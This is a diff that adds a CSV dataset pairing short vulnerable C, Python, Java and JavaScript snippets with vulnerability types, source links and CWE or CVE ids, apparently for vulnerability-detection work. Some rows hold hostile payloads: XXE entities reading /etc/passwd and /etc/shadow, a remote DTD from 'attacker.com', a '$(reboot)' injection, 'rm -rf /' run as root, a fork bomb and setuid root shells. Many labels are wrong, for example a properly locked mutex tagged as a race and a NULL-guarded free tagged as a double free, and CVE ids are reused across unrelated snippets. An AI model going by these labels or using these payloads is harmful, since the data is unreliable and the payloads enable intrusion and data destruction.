@@ -1,0 +1,315 @@
+vuln_type,code,source,cwe_or_cve_type
+buffer_overflow,"char buf[1]; strcpy(buf, input);",https://samate.nist.gov/SRD/testsuite.php,CWE-121
+heap_overflow,"p = malloc(len); memcpy(p, data, data_len);",https://www.cve.org/CVERecord/SearchResults?query=cpp,CVE-2025-0838
+use_after_free,free(ptr); ptr->val = 10;,https://socprime.com/blog/cve-2025-14174-vulnerability/,CVE-2025-43529
+double_free,free(x); free(x);,https://svace.pages.ispras.ru/svace-website/docs/3.4.240902/user-guide.html,CWE-415
+integer_overflow,sz = count * sizeof(int); p = malloc(sz);,https://www.cve.org/CVERecord/SearchResults?query=cpp,CVE-2025-63829
+null_dereference,if(p == NULL) { p->field = 1; },https://samate.nist.gov/SRD/testsuite.php,CWE-476
+format_string,printf(user_input);,https://samate.nist.gov/SRD/testsuite.php,CWE-134
+race_condition,static int seq = 0; return seq++;,https://www.dcc.fc.up.pt/~edrdo/QSES1819/lectures/qses-13-concurrency.pdf,CWE-366
+deadlock,queue.dequeue(timeout=-1);,https://www.jki.net/blog/jki-top-25-security-risks-for-labview-applications-2025,CWE-833
+toctou,"if(access(f, W_OK)==0){ fd=open(f, ""w""); }",https://www.dcc.fc.up.pt/~edrdo/QSES1819/lectures/qses-13-concurrency.pdf,CWE-367
+sql_injection,"query = ""SELECT * FROM users WHERE id = "" + id;",https://www.kaggle.com/datasets/ziya07/code-vulnerabilities-dataset,CWE-89
+command_injection,"system(""ping "" + user_input);",https://nvd.nist.gov/vuln/detail/CVE-2023-52163,CWE-78
+path_traversal,"file = open(""/app/data/"" + req.query.path);",https://www.recordedfuture.com/blog/august-2025-cve-landscape,CVE-2025-8088
+xml_entity_expansion,"<!ENTITY xxe SYSTEM ""file:///etc/passwd"">",https://www.cve.org/CVERecord/SearchResults?query=SysAid,CVE-2025-2777
+denial_of_service,regex = /([a-zA-Z]+)*$/; regex.test(long_str);,https://github.com/advisories,CVE-2025-68475
+uninitialized_memory_read,int x; if(y) x=1; return x;,https://www.cybersecurity-help.cz/vdb/SB2021010712,CWE-908
+stack_leak,"copy_to_user(u, &k_struct, sizeof(k_struct));",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-200
+privilege_escalation,"setuid(0); system(""/bin/sh"");",https://github.com/0xMarcio/cve,CVE-2025-32463
+buffer_overflow,"void f(char* s) { char b[2]; sprintf(b, s); }",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-121
+heap_overflow,"char *c = new char[user_size]; memcpy(c, src, 1024);",https://www.cve.org/CVERecord/SearchResults?query=cpp,CVE-2025-0838
+use_after_free,obj->Release(); obj->DoWork();,https://www.zero-day.cz/database/,CWE-416
+double_free,kfree(p);... goto err; err: kfree(p);,https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-415
+integer_overflow,if (len + 1 > max) return;,https://github.com/JafarAkhondali/Morefixes,CWE-190
+null_dereference,node = find(id); return node->next;,https://samate.nist.gov/SRD/testsuite.php,CWE-476
+format_string,"syslog(LOG_ERR, user_provided_string);",https://samate.nist.gov/SRD/testsuite.php,CWE-134
+race_condition,if (!init) { init = true; setup(); },https://samate.nist.gov/SRD/testsuite.php,CWE-362
+deadlock,lock(A); lock(B);... lock(B); lock(A);,https://capec.mitre.org/data/xml/capec_v1.1.xml,CWE-833
+toctou,"stat(path, &st); fp = fopen(path, ""w"");",https://feedly.com/cve/cwe/367?page=3,CVE-2023-32001
+sql_injection,"db.execute(f""DELETE FROM logs WHERE user='{user}'"")",https://github.com/OpenInternet/Infuse/blob/main/content/learning-path/4/module-2.en.md,CWE-89
+command_injection,"os.popen(""ls "" + folder_name);",https://github.com/advisories,CWE-78
+path_traversal,"res.sendFile(""../"" + req.params.filename);",https://www.tenable.com/cve/newest?page=0,CVE-2025-67845
+xml_entity_expansion,"parser.setFeature(XXE_FEATURE, true);",https://security.docs.wso2.com/en/latest/security-guidelines/secure-engineering-guidelines/secure-coding-guidlines/general-recommendations-for-secure-coding/,CWE-611
+denial_of_service,while(true) { malloc(1024); },https://www.tenable.com/cve/newest?page=0,CWE-770
+uninitialized_memory_read,"struct foo f; f.a = 1; write(fd, &f, sizeof(f));",https://nvd.nist.gov/vuln/detail/CVE-2019-9805,CWE-908
+stack_leak,"struct { int a; char b; } s; copy_to_user(p, &s, 8);",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-200
+privilege_escalation,capability.add(CAP_SYS_ADMIN);,https://www.sentinelone.com/vulnerability-database/cve-2024-36401/,CWE-269
+buffer_overflow,while(*src) *dest++ = *src++;,https://samate.nist.gov/SRD/testsuite.php,CWE-120
+heap_overflow,void* p = alloca(size);,https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-121
+use_after_free,delete p; event_queue.push([p]{ p->run(); });,https://jfrog.com/blog/curl-and-libcurl-uaf-cve-2024-6197/,CVE-2024-6197
+double_free,if(MyTrue) { free(p); } free(p);,https://drops.dagstuhl.de/storage/00lipics/lipics-vol333-ecoop2025/LIPIcs.ECOOP.2025.14/LIPIcs.ECOOP.2025.14.pdf,CWE-415
+integer_overflow,int j = i + 1; // where i is INT_MAX,https://samate.nist.gov/SRD/testsuite.php,CWE-190
+null_dereference,"char *p = getenv(""PATH""); return p;",https://samate.nist.gov/SRD/testsuite.php,CWE-476
+format_string,"sprintf(dest, ""%s"", user_input);",https://samate.nist.gov/SRD/testsuite.php,CWE-134
+race_condition,"val = map.get(key); map.put(key, val + 1);",https://samate.nist.gov/SRD/testsuite.php,CWE-362
+deadlock,synchronized(resA) { synchronized(resB) {...} },https://github.com/Ericsson/secure_coding_one_stop_shop_for_python,CWE-833
+toctou,if(verify_signature(file)) { run(file); },https://www.zero-day.cz/database/,CVE-2025-47827
+sql_injection,"cursor.execute(""SELECT info FROM data WHERE key='%s'"" % key)",https://www.tenable.com/cve/newest?page=0,CVE-2025-14939
+command_injection,"exec(""cat "" + file);",https://www.cisa.gov/known-exploited-vulnerabilities-catalog,CWE-78
+path_traversal,"extract_archive(user_zip, target_dir=""/tmp/out"")",https://hiddenlayer.com/sai-security-advisory/,CVE-2024-0129
+xml_entity_expansion,DocumentBuilderFactory.newInstance().newDocumentBuilder().parse(input),https://security.docs.wso2.com/en/latest/security-guidelines/secure-engineering-guidelines/secure-coding-guidlines/general-recommendations-for-secure-coding/,CWE-611
+denial_of_service,process.exit(1); // triggered via remote error,https://github.com/advisories,CWE-730
+uninitialized_memory_read,"char buf; recv(s, buf, 512, 0); send(s, buf, 512, 0);",https://www.cybersecurity-help.cz/vdb/SB2021010712,CWE-908
+stack_leak,return (long)&local_buffer;,https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-200
+privilege_escalation,"write(""/proc/self/mem"", shellcode);",https://github.com/0xMarcio/cve,CVE-2024-1086
+buffer_overflow,"strncat(dest, src, strlen(src));",https://samate.nist.gov/SRD/testsuite.php,CWE-120
+heap_overflow,"buffer = malloc(16); fgets(buffer, 128, stdin);",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-122
+use_after_free,"free(ptr); log_debug(""ptr value %d"", ptr->v);",https://jfrog.com/blog/curl-and-libcurl-uaf-cve-2024-6197/,CWE-416
+double_free,"kref_put(&obj->ref, release_obj);... kfree(obj);",https://www.cisa.gov/news-events/bulletins/sb25-090,CWE-415
+integer_overflow,if(N * S > max) return; // N*S overflows,https://www.cve.org/CVERecord/SearchResults?query=cpp,CVE-2025-63829
+null_dereference,void* p = malloc(0); *p = 'a';,https://samate.nist.gov/SRD/testsuite.php,CWE-476
+format_string,"fprintf(stderr, user_input);",https://samate.nist.gov/SRD/testsuite.php,CWE-134
+race_condition,pthread_mutex_lock(&m); x++; pthread_mutex_unlock(&m);,https://samate.nist.gov/SRD/testsuite.php,CWE-362
+deadlock,while(locked) { sleep(1); },https://www.jki.net/blog/jki-top-25-security-risks-for-labview-applications-2025,CWE-833
+toctou,if (!exists(dir)) { mkdir(dir); },https://www.dcc.fc.up.pt/~edrdo/QSES1819/lectures/qses-13-concurrency.pdf,CWE-367
+sql_injection,"db.query(""SELECT * FROM items ORDER BY "" + sort_column)",https://www.tenable.com/cve/newest?page=0,CWE-89
+command_injection,"subprocess.run([""sh"", ""-c"", ""echo "" + message])",https://www.cisa.gov/news-events/bulletins/sb25-090,CVE-2024-49564
+path_traversal,"filepath = ""/var/www/uploads/"" + user_provided_name;",https://github.com/advisories,CVE-2025-65713
+xml_entity_expansion,Reader reader = new StringReader(xml); parser.setInput(reader);,https://security.docs.wso2.com/en/latest/security-guidelines/secure-engineering-guidelines/secure-coding-guidlines/general-recommendations-for-secure-coding/,CWE-611
+denial_of_service,handle_chunked_input(unlimited_size);,https://www.cve.org/CVERecord/SearchResults?query=cpp,CVE-2025-53629
+uninitialized_memory_read,MemBump::new() { /* missing init */ },https://www.miggo.io/vulnerability-database/cve/GHSA-xrrq-rrgq-h89w,CWE-908
+stack_leak,"pr_info(""Faulty: leak %p"", &local_var);",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-200
+privilege_escalation,"modify_registry_key(""HKLM\\SOFTWARE\\Startup"", val);",https://www.recordedfuture.com/blog/august-2025-cve-landscape,CWE-269
+buffer_overflow,gets(stdin_buf);,https://samate.nist.gov/SRD/testsuite.php,CWE-120
+heap_overflow,"p = (char*)malloc(sizeof(char)*len); strcpy(p, src);",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-122
+use_after_free,ptr = new int; delete ptr; *ptr = 5;,https://samate.nist.gov/SRD/testsuite.php,CWE-416
+double_free,free(ptr); if(err) free(ptr);,https://drops.dagstuhl.de/storage/00lipics/lipics-vol333-ecoop2025/LIPIcs.ECOOP.2025.14/LIPIcs.ECOOP.2025.14.pdf,CWE-415
+integer_overflow,unsigned int i = 0; i--;,https://samate.nist.gov/SRD/testsuite.php,CWE-191
+null_dereference,char *p = NULL; int len = strlen(p);,https://samate.nist.gov/SRD/testsuite.php,CWE-476
+format_string,"vsnprintf(buf, sizeof(buf), fmt, ap);",https://samate.nist.gov/SRD/testsuite.php,CWE-134
+race_condition,if (count < MAX) { buffer[count++] = data; },https://samate.nist.gov/SRD/testsuite.php,CWE-362
+deadlock,EnterCriticalSection(&cs); // Missing Leave,https://samate.nist.gov/SRD/testsuite.php,CWE-833
+toctou,if (user_allowed(file)) { serve(file); },https://www.dcc.fc.up.pt/~edrdo/QSES1819/lectures/qses-13-concurrency.pdf,CWE-367
+sql_injection,"f""SELECT * FROM table WHERE col LIKE '%{pattern}%'""",https://www.tenable.com/cve/newest?page=0,CWE-89
+command_injection,"os.system(f""git checkout {branch_name}"")",https://www.tenable.com/cve/newest?page=0,CVE-2025-68398
+path_traversal,ZipFile(file).extractall(path),https://www.recordedfuture.com/blog/august-2025-cve-landscape,CVE-2025-8088
+xml_entity_expansion,XMLReader reader = XMLReaderFactory.createXMLReader();,https://security.docs.wso2.com/en/latest/security-guidelines/secure-engineering-guidelines/secure-coding-guidlines/general-recommendations-for-secure-coding/,CWE-611
+denial_of_service,inflating_compressed_stream(no_limit);,https://github.com/Ericsson/secure_coding_one_stop_shop_for_python,CWE-400
+uninitialized_memory_read,int *p = malloc(sizeof(int)); return *p;,https://www.cybersecurity-help.cz/vdb/SB2021010712,CWE-908
+stack_leak,"printk(""Address: %lx"", (unsigned long)stack_ptr);",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-200
+privilege_escalation,overwrite_vtable_pointer(obj);,https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-269
+buffer_overflow,"memcpy(dest, src, user_len);",https://samate.nist.gov/SRD/testsuite.php,CWE-121
+heap_overflow,"void *p = malloc(10); memset(p, 0, 100);",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-122
+use_after_free,ptr = malloc(10); free(ptr); return ptr;,https://samate.nist.gov/SRD/testsuite.php,CWE-416
+double_free,char* p = malloc(10); free(p); free(p);,https://svace.pages.ispras.ru/svace-website/docs/3.4.240902/user-guide.html,CWE-415
+integer_overflow,short s = 32767; s++;,https://samate.nist.gov/SRD/testsuite.php,CWE-190
+null_dereference,struct s *obj = NULL; obj->func();,https://samate.nist.gov/SRD/testsuite.php,CWE-476
+format_string,"syslog(priority, msg);",https://samate.nist.gov/SRD/testsuite.php,CWE-134
+race_condition,if (session.active) { session.process(); },https://samate.nist.gov/SRD/testsuite.php,CWE-362
+deadlock,sem_wait(&s1); sem_wait(&s2);,https://samate.nist.gov/SRD/testsuite.php,CWE-833
+toctou,check_permissions(p); op(p); // symlink swap,https://www.dcc.fc.up.pt/~edrdo/QSES1819/lectures/qses-13-concurrency.pdf,CWE-367
+sql_injection,"strSql = ""SELECT * FROM users WHERE username = '"" + strUser + ""'"";",https://samate.nist.gov/SRD/testsuite.php,CWE-89
+command_injection,time_tzsetup.cgi?timezone=$(reboot),https://www.cisa.gov/known-exploited-vulnerabilities-catalog,CVE-2023-52163
+path_traversal,"if (path.contains("".."")) throw Error(); // %2e%2e bypass",https://www.cve.org/CVERecord/SearchResults?query=cpp,CVE-2025-0825
+xml_entity_expansion,SAXParserFactory.newInstance().newSAXParser().parse(xml),https://security.docs.wso2.com/en/latest/security-guidelines/secure-engineering-guidelines/secure-coding-guidlines/general-recommendations-for-secure-coding/,CWE-611
+denial_of_service,db_connection_pool.exhaust();,https://www.tenable.com/cve/newest?page=0,CWE-770
+uninitialized_memory_read,"ptr::write(ptr as *mut Cell<usize>, Cell::new(0));",https://www.miggo.io/vulnerability-database/cve/GHSA-xrrq-rrgq-h89w,CWE-908
+stack_leak,"copy_to_user(arg, &kernel_data, 1024);",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-200
+privilege_escalation,"setresuid(0, 0, 0); execve(""/bin/sh"",...);",https://github.com/0xMarcio/cve,CVE-2024-1086
+buffer_overflow,"fread(buffer, 1, 100, fp);",https://samate.nist.gov/SRD/testsuite.php,CWE-120
+heap_overflow,"p = malloc(16); strcpy(p, ""This string is way longer than sixteen characters."");",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-122
+use_after_free,free(ptr); ptr->x = 5; free(ptr);,https://jfrog.com/blog/curl-and-libcurl-uaf-cve-2024-6197/,CWE-416
+double_free,delete x; if (fail) delete x;,https://svace.pages.ispras.ru/svace-website/docs/3.4.240902/user-guide.html,CWE-415
+integer_overflow,x = a + b; // where a+b > UINT_MAX,https://samate.nist.gov/SRD/testsuite.php,CWE-190
+null_dereference,if(!obj) return obj->data;,https://samate.nist.gov/SRD/testsuite.php,CWE-476
+format_string,printf(format_arg); // format_arg is user-controlled,https://samate.nist.gov/SRD/testsuite.php,CWE-134
+race_condition,if (x == 0) { x = compute(); },https://samate.nist.gov/SRD/testsuite.php,CWE-362
+deadlock,pthread_mutex_lock(&m1); pthread_mutex_lock(&m2);,https://samate.nist.gov/SRD/testsuite.php,CWE-833
+toctou,if (is_link(file)) { file = readlink(file); },https://www.dcc.fc.up.pt/~edrdo/QSES1819/lectures/qses-13-concurrency.pdf,CWE-367
+sql_injection,query = 'SELECT * FROM items WHERE name = ' + name_input,https://www.kaggle.com/datasets/ziya07/code-vulnerabilities-dataset,CWE-89
+command_injection,os.system('cat ' + filename),https://github.com/advisories,CWE-78
+path_traversal,res.download('/etc/' + req.params.file);,https://www.tenable.com/cve/newest?page=0,CVE-2025-67845
+xml_entity_expansion,DocumentBuilder.parse(new InputSource(new StringReader(xml))),https://security.docs.wso2.com/en/latest/security-guidelines/secure-engineering-guidelines/secure-coding-guidlines/general-recommendations-for-secure-coding/,CWE-611
+denial_of_service,for(i=0; i<10000; i++) { fork(); },https://github.com/advisories,CWE-400
+uninitialized_memory_read,int a[1]; return a[2];,https://www.cybersecurity-help.cz/vdb/SB2021010712,CWE-908
+stack_leak,"pr_info(""Local address %p\n"", &local_var);",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-200
+privilege_escalation,"exec_as_root(""rm -rf /"");",https://github.com/0xMarcio/cve,CVE-2025-32463
+buffer_overflow,"char b[3]; sprintf(b, ""%s"", s);",https://samate.nist.gov/SRD/testsuite.php,CWE-121
+heap_overflow,"char* p = new char[2]; memcpy(p, ""123456"", 7);",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-122
+use_after_free,ptr = malloc(8); free(ptr); ptr = 1;,https://samate.nist.gov/SRD/testsuite.php,CWE-416
+double_free,free(ptr); ptr = malloc(8); free(ptr); free(ptr);,https://svace.pages.ispras.ru/svace-website/docs/3.4.240902/user-guide.html,CWE-415
+integer_overflow,int i = 0x7FFFFFFF; i++;,https://samate.nist.gov/SRD/testsuite.php,CWE-190
+null_dereference,void* p = 0; return *(int*)p;,https://samate.nist.gov/SRD/testsuite.php,CWE-476
+format_string,"syslog(LOG_INFO, msg);",https://samate.nist.gov/SRD/testsuite.php,CWE-134
+race_condition,x = shared_var; x++; shared_var = x;,https://samate.nist.gov/SRD/testsuite.php,CWE-362
+deadlock,L1.acquire(); L2.acquire(); // Thread 2: L2.acquire(); L1.acquire();,https://samate.nist.gov/SRD/testsuite.php,CWE-833
+toctou,"access(path, R_OK); f = fopen(path, ""r"");",https://www.dcc.fc.up.pt/~edrdo/QSES1819/lectures/qses-13-concurrency.pdf,CWE-367
+sql_injection,"db.execute(""UPDATE users SET email='"" + email + ""' WHERE id=1"")",https://www.kaggle.com/datasets/ziya07/code-vulnerabilities-dataset,CWE-89
+command_injection,"subprocess.call(""ping "" + host, shell=True)",https://github.com/advisories,CWE-78
+path_traversal,"open(""../../etc/passwd"")",https://www.recordedfuture.com/blog/august-2025-cve-landscape,CVE-2025-8088
+xml_entity_expansion,"<!ENTITY % remote SYSTEM ""http://attacker.com/evil.dtd"">",https://www.cve.org/CVERecord/SearchResults?query=SysAid,CVE-2025-2777
+denial_of_service,while(1) { malloc(1024*1024); },https://www.tenable.com/cve/newest?page=0,CWE-770
+uninitialized_memory_read,"char* s; printf(""%s"", s);",https://www.cybersecurity-help.cz/vdb/SB2021010712,CWE-908
+stack_leak,"printk(""Leaking address %p\n"", &stack_var);",https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-200
+privilege_escalation,"update_user_permissions(uid, 'ADMIN');",https://github.com/0xMarcio/cve,CVE-2025-32463
+buffer_overflow,"char b[1]; scanf(""%s"", b);",https://samate.nist.gov/SRD/testsuite.php,CWE-120
+heap_overflow,p = malloc(10); for(i=0; i<=10; i++) p[i]=0;,https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-122
+use_after_free,"realloc(p, 2048); // original p might be freed",https://samate.nist.gov/SRD/testsuite.php,CWE-416
+double_free,kfree(skb);... kfree(skb);,https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-415
+integer_overflow,if (count + 1 < max) { // count + 1 can overflow },https://github.com/JafarAkhondali/Morefixes,CWE-190
+null_dereference,struct Node* n = head; head = head->next;,https://samate.nist.gov/SRD/testsuite.php,CWE-476
+format_string,"fprintf(f, user_str);",https://samate.nist.gov/SRD/testsuite.php,CWE-134
+race_condition,if (file_exists(p)) { unlink(p); },https://samate.nist.gov/SRD/testsuite.php,CWE-362
+deadlock,sem_wait(&s); // without sem_post,https://samate.nist.gov/SRD/testsuite.php,CWE-833
+toctou,"lstat(file, &st); if(st.st_uid == 0) open(file, ""r"");",https://www.dcc.fc.up.pt/~edrdo/QSES1819/lectures/qses-13-concurrency.pdf,CWE-367
+sql_injection,SELECT * FROM users WHERE user='%s' AND pass='%s',https://www.kaggle.com/datasets/ziya07/code-vulnerabilities-dataset,CWE-89
+command_injection,`ping ${input}`,https://github.com/advisories,CWE-78
+path_traversal,include($user_page);,https://www.recordedfuture.com/blog/august-2025-cve-landscape,CVE-2025-8088
+xml_entity_expansion,XMLReaderFactory.createXMLReader().parse(xml_input);,https://security.docs.wso2.com/en/latest/security-guidelines/secure-engineering-guidelines/secure-coding-guidlines/general-recommendations-for-secure-coding/,CWE-611
+denial_of_service,recursive_directory_walk(infinite_symlink);,https://github.com/advisories,CWE-674
+uninitialized_memory_read,int x; return x;,https://www.cybersecurity-help.cz/vdb/SB2021010712,CWE-908
+stack_leak,return (long)__builtin_frame_address(0);,https://github.com/ZeoVan/MSR_20_Code_vulnerability_CSV_Dataset,CWE-200
+privilege_escalation,"chmod(""/bin/sh"", 04755);",https://github.com/0xMarcio/cve,CVE-2025-32463
+privilege_escalation,win_service.run_as_system(evil_cmd);,https://www.zero-day.cz/database/,CVE-2025-1014
+privilege_escalation,"setresuid(0, 0, 0); execve(""/bin/sh"",...);",https://github.com/0xMarcio/cve,CVE-2024-1086z
+buffer_overflow,"char buf[8]; sscanf(input, ""%33c"", buf);",NVD / Tenda AC10,CVE-2025-67073 / CWE-120
+heap_overflow,"void *p = malloc(len); memcpy(p, input, len + 1);",Wiz / MS SQL Server,CVE-2025-49717 / CWE-122
+use_after_free,free(obj); obj->method();,Trend Micro / Chrome,CVE-2025-1006 / CWE-416
+double_free,free(p);... if (error) free(p);,OSV / glibc,CVE-2025-8058 / CWE-415
+integer_overflow,if (size + padding > MAX_INT) // wrap to small val,NVD / AMD XRT,CVE-2025-48510 / CWE-190
+null_dereference,if (!ptr) { log(ptr->name); },OSV / sipgo,GO-2025-4244 / CWE-476
+format_string,"syslog(LOG_ERR, user_msg); // missing %s",OWASP / Veracode,CWE-134
+race_condition,"if (access(f, W_OK) == 0) { fd = open(f, O_WRONLY); }",CISA / AMI BIOS,CVE-2024-42444 / CWE-362
+deadlock,pthread_mutex_lock(&m1); pthread_mutex_lock(&m2);,CWE / Klocwork,CWE-833
+toctou,check_access(path);... open_file(path);,CISA / AptioV,CVE-2024-42444 / CWE-367
+sql_injection,"db.query(""SELECT * FROM users WHERE id = "" + id)",Veracode / Fortinet,CVE-2025-25257 / CWE-89
+command_injection,"os.system(""ping "" + host_input)",GitHub / Langflow,CVE-2025-3248 / CWE-77
+path_traversal,"open(""/uploads/"" + filename)",OSV / WinRAR,CVE-2025-6218 / CWE-22
+xml_entity_expansion,"<!ENTITY xxe SYSTEM ""file:///etc/shadow"">",Tenable / OpenLiberty,CVE-2024-40094 / CWE-611
+denial_of_service,while (ptr!= NULL) { ptr = ptr->next; } // circular,React / SocPrime,CVE-2025-55184 / CWE-835
+uninitialized_memory_read,struct s *ptr = malloc(sizeof(s)); return ptr->val;,NVD / SketchUp,CVE-2025-2024 / CWE-457
+stack_leak,"int i; printf(""%d %d %d %d %d"", i, i, i, i, i);",Trend Micro / LDAP,CVE-2024-49113 / CWE-200
+privilege_escalation,if (req.role == 'admin') { do_admin(); } // no verify,0xMarcio / sudo,CVE-2025-32463 / CWE-269
+buffer_overflow,"memcpy(dest, src, strlen(src)); // dest is fixed",GitHub / Git,CVE-2025-48386 / CWE-121
+heap_overflow,char *buf = new char[size]; buf[size] = '\0';,NIST SARD / Wiz,CVE-2025-14015 / CWE-122
+use_after_free,delete obj;... std::cout << obj->id;,Zeropath / Chrome,CVE-2025-9864 / CWE-416
+double_free,free(p); p = NULL; free(p); // safe if NULL,OSV / glibc,CVE-2025-8058 / CWE-415
+integer_overflow,"offset = start + length; // if start=MAX-1, len=2",NVD / AMD uProf,CVE-2025-48510 / CWE-190
+null_dereference,void *p = 0; int x = *(int*)p;,OSV / sipgo,GO-2025-4244 / CWE-476
+format_string,printf(req.body.username);,OWASP / Veracode,CWE-134
+race_condition,counter++; // if multiple threads access counter,CISA / AMI BIOS,CVE-2024-42444 / CWE-362
+deadlock,"Thread 1: lock A, lock B; Thread 2: lock B, lock A",CWE / Klocwork,CWE-833
+toctou,"stat(path, &st);... f = fopen(path, ""r"");",CISA / AptioV,CVE-2024-42444 / CWE-367
+sql_injection,"db.execute(""DELETE FROM logs WHERE id="" + id)",Veracode / Fortinet,CVE-2025-25257 / CWE-89
+command_injection,"exec(""sh script.sh "" + args)",GitHub / Langflow,CVE-2025-3248 / CWE-78
+path_traversal,"path = ""/var/www/html/"" + request.args['file']",OSV / WinRAR,CVE-2025-6218 / CWE-22
+xml_entity_expansion,DocumentBuilder db = dbf.newDocumentBuilder();,Tenable / OpenLiberty,CVE-2024-40094 / CWE-611
+denial_of_service,for (int i=0; i<input_len; i++) { recurse(); },React / SocPrime,CVE-2025-55184 / CWE-400
+uninit_mem_read,struct node n; return n.data;,NVD / SketchUp,CVE-2025-2024 / CWE-457
+stack_leak,"void f() { int x; send_to_network(&x, 4); }",Trend Micro / LDAP,CVE-2024-49113 / CWE-200
+privilege_escalation,"setresuid(0, 0, 0); system(""/bin/sh"");",0xMarcio / sudo,CVE-2025-32463 / CWE-269
+buffer_overflow,while(*s) { *d++ = *s++; } // no length check,GitHub / Git,CVE-2025-48386 / CWE-120
+heap_overflow,"char *p = (char*)malloc(10); strcpy(p, ""too long str"");",NIST SARD / Wiz,CVE-2025-14015 / CWE-122
+use_after_free,free(p); p = malloc(10); use(old_p_alias);,Zeropath / Chrome,CVE-2025-9864 / CWE-416
+double_free,free(p);... switch(v) { case 1: free(p); },OSV / glibc,CVE-2025-8058 / CWE-415
+integer_overflow,if (x > 0 && y > 0 && x + y < 0) {... },NVD / AMD uProf,CVE-2025-48510 / CWE-190
+null_dereference,ptr = lookup(key); if (ptr->valid) {... },OSV / sipgo,GO-2025-4244 / CWE-476
+format_string,"sprintf(buffer, user_input);",OWASP / Veracode,CWE-134
+race_condition,if (shared_val == 0) { shared_val = 1; },CISA / AMI BIOS,CVE-2024-42444 / CWE-362
+deadlock,while(!ready) { lock(res); },CWE / Klocwork,CWE-833
+toctou,if (is_link(p)) { exit(); } f = open(p);,CISA / AptioV,CVE-2024-42444 / CWE-367
+sql_injection,"query = ""UPDATE users SET pass='"" + p + ""'""",Veracode / Fortinet,CVE-2025-25257 / CWE-89
+command_injection,"system(""curl "" + url)",GitHub / Langflow,CVE-2025-3248 / CWE-78
+path_traversal,"filepath = base_dir + ""/"" + user_file;",OSV / WinRAR,CVE-2025-6218 / CWE-22
+xml_entity_expansion,"parser.setFeature(GENERAL_ENTITIES, true);",Tenable / OpenLiberty,CVE-2024-40094 / CWE-611
+denial_of_service,"String.join("""", Collections.nCopies(1000000, ""a""))",React / SocPrime,CVE-2025-55184 / CWE-400
+uninit_mem_read,int x; return x;,NVD / SketchUp,CVE-2025-2024 / CWE-457
+stack_leak,"char buf; read(fd, buf, 50); write(out, buf, 100);",Trend Micro / LDAP,CVE-2024-49113 / CWE-200
+privilege_escalation,if (cookie.user == 'admin') { is_admin = true; },0xMarcio / sudo,CVE-2025-32463 / CWE-269
+sql_injection,query = 'SELECT * FROM customers WHERE email = ' + email_input,Kaggle / Code-Vulnerabilities,CWE-89
+sql_injection,db.execute('SELECT * FROM employees WHERE id = ' + user_input),Kaggle / Code-Vulnerabilities,CWE-89
+sql_injection,cursor.execute('SELECT * FROM users WHERE username = ' + user_input),Kaggle / Code-Vulnerabilities,CWE-89
+path_traversal,"file_path = os.path.join(base, user_input);",Wiz / Weblate,CVE-2025-68279 / CWE-22
+denial_of_service,"Regex r = new Regex(""(a+)+$""); r.Match(long_a_str);",Hugging Face / Transformers,CVE-2025-3263 / CWE-1333
+privilege_escalation,"chroot(path); setuid(0); execvp(""/bin/sh"");",0xMarcio / sudo,CVE-2025-32463 / CWE-269
+integer_overflow,uint16_t n = count1 + count2; // overflows to 0,CISA / AMD XRT,CVE-2025-48510 / CWE-190
+null_dereference,if (config == NULL) { handle(config->value); },OSV / sipgo,GO-2025-4244 / CWE-476
+race_condition,if (!lock_exists()) { create_lock(); },CISA / AptioV,CVE-2024-42444 / CWE-362
+format_string,"fprintf(stderr, req->query_param);",Veracode /.NET,CWE-134
+xml_entity_expansion,"parser.setFeature(""external-entities"", true);",Tenable / OpenLiberty,CVE-2024-40094 / CWE-611
+double_free,delete obj;... if (obj) { delete obj; },OSV / glibc,CVE-2025-8058 / CWE-415
+heap_overflow,"char *h = new char; memcpy(h, data, 32);",NVD / SQL Server,CVE-2025-49717 / CWE-122
+uninit_mem_read,int x; switch(v) { case 1: x=5; } return x;,NVD / SketchUp,CVE-2025-2024 / CWE-457
+path_traversal,"response.send_file(""../../etc/passwd"");",GitHub / Weblate,CVE-2025-68279 / CWE-22
+command_injection,"subprocess.Popen(""echo "" + msg, shell=True)",GitHub / Langflow,CVE-2025-3248 / CWE-78
+sql_injection,"String accountBalanceQuery = ""..."" + request.getParameter(""user_id"");",Veracode / Java,CWE-89
+sql_injection,"string accountBalanceQuery = $""...{accountID}"";",Veracode /.NET,CWE-89
+command_injection,"execSync(""git clone "" + repo_url);",NVD / MCP Server,CVE-2025-53355 / CWE-78
+sql_injection,"String q = ""SELECT data FROM table WHERE key="" + k;",Wordfence / wpForo,CVE-2025-13126 / CWE-89
+use_after_free,Element *e = list.pop(); free(e); e->update();,Zeropath / Chrome,CVE-2025-9864 / CWE-416
+buffer_overflow,"char b; strcpy(b, getenv(""PATH""));",GitHub / Git,CVE-2025-48386 / CWE-120
+command_injection,import os; os.system('id'),OffSec / Langflow,CVE-2025-3248 / CWE-78
+denial_of_service,while(true) { spawn_thread(); },React / SocPrime,CVE-2025-55184 / CWE-400
+privilege_escalation,if (user_id == 0 | | check_sudo_cap()) {... },0xMarcio / sudo,CVE-2025-32463 / CWE-269
+sql_injection,"sql = ""SELECT * FROM data WHERE user='"" + name + ""'""",Veracode / Fortinet,CVE-2025-25257 / CWE-89
+command_injection,"os.system(""echo "" + user_input)",GitHub / Langflow,CVE-2025-3248 / CWE-78
